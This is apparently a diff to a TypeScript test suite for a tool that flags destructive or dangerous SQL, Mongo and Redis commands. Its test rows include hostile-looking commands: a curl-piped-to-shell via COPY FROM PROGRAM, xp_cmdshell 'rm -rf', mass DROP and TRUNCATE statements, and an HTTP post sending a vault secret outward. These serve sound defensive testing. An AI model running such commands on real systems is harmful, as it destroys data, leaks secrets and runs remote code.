@@ -71,7 +71,7 @@ const WRITES: Row[] = [
   ['INSERT INTO t VALUES (1)', 'insert(t)'],
   ['INSERT INTO t VALUES (1) ON CONFLICT (id) DO UPDATE SET a=1', 'insert(t)'],
   ['INSERT INTO t VALUES (1) ON DUPLICATE KEY UPDATE a=1', 'insert(t)'],
-  ['MERGE INTO t USING s ON a WHEN MATCHED THEN DELETE', 'update_where(t)'],
+  ['MERGE INTO t USING s ON a WHEN MATCHED THEN DELETE', 'delete_where(t)'],
 ];
 
 const DDL: Row[] = [
@@ -107,12 +107,12 @@ const HIDDEN: Row[] = [
   ["EXEC sp_MSforeachtable 'DROP TABLE ?'", 'drop_table()!'],
   ["SET @s = CONCAT('DROP TABLE ', @t); PREPARE st FROM @s;", 'other() ; other(st) ; drop_table()!'],
   ["IF OBJECT_ID('x') IS NOT NULL DROP TABLE x", 'drop_table(x)!'],
-  ['USE prod\nGO\nDROP TABLE x\nGO', 'other() ; drop_table(x)!'],
+  ['USE prod\nGO\nDROP TABLE x\nGO', 'other() ; drop_table(prod.x)!'],
   ['BEGIN; DROP TABLE x; ROLLBACK;', 'other() ; drop_table(x)! ; other()'],
   ['EXPLAIN ANALYZE DELETE FROM t', 'delete_all(t)!'],
   ['EXPLAIN (ANALYZE, BUFFERS) DELETE FROM t', 'delete_all(t)!'],
   ["SELECT 'DROP TABLE '||t||';' FROM pg_tables \\gexec", 'select(pg_tables) ; drop_table()!'],
-  ['\\c prod\nDROP TABLE x;', 'other(prod) ; drop_table(x)!'],
+  ['\\c prod\nDROP TABLE x;', 'other(prod) ; drop_table(prod.public.x)!'],
   ["SELECT 'it\\'s'; DROP TABLE x", 'select() ; drop_table(x)!'],
 ];
 
@@ -231,6 +231,49 @@ describe('analyzeRedis', () => {
   });
 });
 
+describe('whole table effects in other words', () => {
+  const rows: Row[] = [
+    ['delete from users where id is not null returning id', 'delete_all(users)!'],
+    ['delete from orders o where o.id >= 1', 'delete_all(orders)!'],
+    ["delete from t where uuid <> ''", 'delete_all(t)!'],
+    ['delete from orders where id in (select id from orders)', 'delete_all(orders)!'],
+    ['delete from orders where id in (select id from orders where x = 1)', 'delete_where(orders)'],
+    ['delete from orders where id in (select id from orders limit 5)', 'delete_where(orders)'],
+    ['delete from orders where id in (select id from dupes)', 'delete_where(orders)'],
+    ['delete from users where deleted_at is not null', 'delete_where(users)'],
+    ['delete from o where user_id > 0', 'delete_where(o)'],
+    ['delete from o where id > 10', 'delete_where(o)'],
+    ['merge into c using (select 1) s on true when matched then delete', 'delete_all(c)!'],
+    ['merge into c using s on 1=0 when not matched by source then delete', 'delete_all(c)!'],
+    ['merge into c using s on 1=1 when matched and c.x = 1 then delete', 'delete_where(c)'],
+    ['create or replace table a.users as select 1', 'drop_table(a.users)!'],
+    ['create or replace temp table x as select 1', 'ddl_create(x)'],
+    ['insert overwrite into c select * from c where 1=0', 'truncate(c)!'],
+    ["insert overwrite table c partition (d='1') select 1", 'insert(c)'],
+    ["select drop_chunks('m', older_than => now() + interval '1 day')", 'delete_all(m)!'],
+    ["select drop_chunks('m', interval '90 days')", 'delete_where(m)'],
+    ['select lo_unlink(oid) from pg_largeobject_metadata', 'delete_all(pg_largeobject_metadata)!'],
+    ['select lo_unlink(123)', 'delete_where()'],
+    ["select dblink_exec('dbname=billing', 'drop table invoices')", 'drop_table(billing.invoices)!'],
+    ["select cron.schedule('n', '0 3 * * *', 'truncate events')", 'truncate(events)!'],
+    ["select cron.schedule_in_database('n', '0 3 * * *', 'truncate events', 'shop')", 'truncate(shop.events)!'],
+    ['.restore /work/fixtures/empty.db', 'other()!'],
+    ['\\c shop\ntruncate orders;', 'other(shop) ; truncate(shop.public.orders)!'],
+    ["attach '/srv/app.db' as a; delete from a.users; delete from b", 'other() ; delete_all(/srv/app.db.users)! ; delete_all(b)!'],
+    ['use role admin; drop table x', 'other() ; drop_table(x)!'],
+  ];
+  it.each(rows)('%s', (sql, want) => {
+    expect(show(analyzeSql(sql))).toBe(want);
+  });
+  it('reads Mongo and Redis replacements', () => {
+    expect(show(analyzeMongo('db.users.aggregate([{$match: {_id: null}}, {$out: "users"}])'))).toBe('drop_table(users)!');
+    expect(show(analyzeMongo('db.users.aggregate([{$out: "totals"}])'))).toBe('insert(users)');
+    expect(show(analyzeMongo('db.getSiblingDB("shop").orders.drop()'))).toBe('drop_table(shop.orders)!');
+    expect(show(analyzeRedis(['REPLICAOF', 'other.host', '6379']))).toBe('drop_database()!');
+    expect(show(analyzeRedis(['REPLICAOF', 'NO', 'ONE']))).toBe('other(NO)');
+  });
+});
+
 describe('nesting limit', () => {
   const deep = (open: string, core: string, close: string, n: number) => open.repeat(n) + core + close.repeat(n);
 
@@ -259,6 +302,43 @@ describe('nesting limit', () => {
     for (const n of [70, 2000]) expect(show(analyzeSql('\\copy '.repeat(n) + 't to x'))).toBe('delete_all()!');
     expect(show(analyzeSql('\\copy t to x'))).toBe('copy_out(t)');
   });
+
+  /** EXECUTE of EXECUTE ..., n deep, around one statement. */
+  const execs = (n: number, core: string): string => {
+    let out = core;
+    for (let i = 0; i < n; i += 1) out = `execute '${out.split("'").join("''")}'`;
+    return out;
+  };
+  const blocks = (n: number, core: string): string => {
+    let out = core;
+    for (let i = 0; i < n; i += 1) out = `do $t${i}$ begin ${out}; end $t${i}$`;
+    return out;
+  };
+  const UNREAD = { op: 'other', object: '', destructive: false, dynamic: true };
+
+  it('reads SQL run by SQL up to the limit, and says so past it', () => {
+    for (const nest of [execs, blocks]) {
+      expect(show(analyzeSql(nest(5, 'drop table x')))).toBe('drop_table(x)!');
+      for (const n of [6, 7, 9]) expect(analyzeSql(nest(n, 'drop table x'))).toEqual([UNREAD]);
+      expect(analyzeSql(nest(6, 'select 1'))).toEqual([UNREAD]);
+    }
+    expect(analyzeSql(`${blocks(6, 'drop table x')}; ${blocks(6, 'drop table y')}`)).toEqual([UNREAD]);
+    expect(analyzeSql(`${blocks(6, 'drop table x')}; drop table y`)).toEqual([UNREAD, { op: 'drop_table', object: 'y', destructive: true }]);
+  });
+
+  it('reads deep and long Mongo text in bounded time', () => {
+    const start = performance.now();
+    for (const open of ['db.a.f(', '(', '[{', '{a:', 'db.a.find().forEach(function(d){']) {
+      expect(analyzeMongo(open.repeat(100000)).some((f) => f.op === 'drop_database')).toBe(true);
+    }
+    expect(performance.now() - start).toBeLessThan(3000);
+    const row = 'db.a.insertOne({a:1});\n';
+    const long = analyzeMongo(row.repeat(20000));
+    expect(long[long.length - 1]).toEqual(UNREAD);
+    expect(analyzeMongo(row.repeat(2000)).every((f) => f.op === 'insert')).toBe(true);
+    const wide = analyzeMongo(deep('db.a.find(', 'a,'.repeat(20000), ')', 40));
+    expect(wide[wide.length - 1]).toEqual(UNREAD);
+  });
 });
 
 describe('constant comparisons', () => {
@@ -271,5 +351,56 @@ describe('constant comparisons', () => {
 
   it('leaves false and row dependent comparisons alone', () => {
     for (const w of FALSE) expect([w, show(analyzeSql(`DELETE FROM t WHERE ${w}`))]).toEqual([w, 'delete_where(t)']);
+  });
+});
+
+describe('tables made in the same text', () => {
+  const ops = (q: string) => analyzeSql(q).map((f) => `${f.op}(${f.object})${f.destructive ? '!' : ''}`);
+  it.each([
+    ['CREATE TEMP TABLE i (a int); DROP TABLE i', ['ddl_create(i)', 'drop_table(i)']],
+    ['CREATE TABLE t AS SELECT 1; DROP TABLE t; DROP TABLE t', ['ddl_create(t)', 'drop_table(t)', 'drop_table(t)!']],
+    ['CREATE TABLE IF NOT EXISTS t(a int); DROP TABLE t', ['ddl_create(t)', 'drop_table(t)!']],
+    ['CREATE TABLE t(a int); ALTER TABLE u RENAME TO t; DROP TABLE t', ['ddl_create(t)', 'ddl_alter(u)', 'drop_table(t)!']],
+    ['CREATE TABLE t(a int); DROP TABLE t, users', ['ddl_create(t)', 'drop_table(t, users)!']],
+  ] as Array<[string, string[]]>)('%s', (q, want) => {
+    expect(ops(q)).toEqual(want);
+  });
+});
+
+describe('commands run by the server, Cypher and Oracle', () => {
+  const ops = (q: string) => analyzeSql(q).map((f) => `${f.op}(${f.object})${f.destructive ? '!' : ''}`);
+  it.each([
+    ["COPY t FROM PROGRAM 'curl http://x | sh'", ['insert(t)', 'other(\\! curl http://x | sh)']],
+    ["EXEC master..xp_cmdshell 'rm -rf /x'", ['other(\\! rm -rf /x)']],
+    ['MATCH (n) DETACH DELETE n', ['delete_all()!']],
+    ['MATCH (n:User {id:1}) DELETE n', ['delete_where(User)']],
+    ['DROP USER shop CASCADE', ['drop_schema(shop)!']],
+    ['DROP USER shop', ['drop_other(shop)']],
+  ] as Array<[string, string[]]>)('%s', (q, want) => {
+    expect(ops(q)).toEqual(want);
+  });
+
+  it('says so when the command cannot be read', () => {
+    expect(analyzeSql('EXEC master.dbo.xp_cmdshell @c')).toEqual([{ op: 'other', object: '', destructive: false, dynamic: true }]);
+  });
+});
+
+describe('losses and secrets that are not in a table', () => {
+  const ops = (q: string) => analyzeSql(q).map((f) => `${f.op}(${f.object})${f.destructive ? '!' : ''}`);
+  it.each([
+    ['select name, decrypted_secret from vault.decrypted_secrets', ['select(vault.decrypted_secrets)', 'other(vault secrets)']],
+    ['select s.* from vault.decrypted_secrets s', ['select(vault.decrypted_secrets)', 'other(vault secrets)']],
+    ['select count(*) from vault.decrypted_secrets', ['select(vault.decrypted_secrets)']],
+    ['select id, name from vault.decrypted_secrets', ['select(vault.decrypted_secrets)']],
+    ["select net.http_post(url:='https://x', headers:=jsonb_build_object('a',(select decrypted_secret from vault.decrypted_secrets where name='k')))", ['select()']],
+    ['ALTER DATABASE [Shop] SET OFFLINE WITH ROLLBACK IMMEDIATE', ['other(offline Shop)']],
+    ['ALTER DATABASE Shop SET RECOVERY SIMPLE', ['ddl_alter(Shop)']],
+    ["REMOVE @stage PATTERN='.*'", ['other(files @stage)']],
+    ['REMOVE @stage/2023/', ['other(files @stage/2023/)']],
+    ['REMOVE @stage/tmp/a.csv', ['other()']],
+    ["REMOVE @stage PATTERN='.*[.]tmp'", ['other()']],
+    ["EXEC sp_MSforeachtable 'DROP TABLE ?'", ['drop_table()!']],
+  ] as Array<[string, string[]]>)('%s', (q, want) => {
+    expect(ops(q)).toEqual(want);
   });
 });
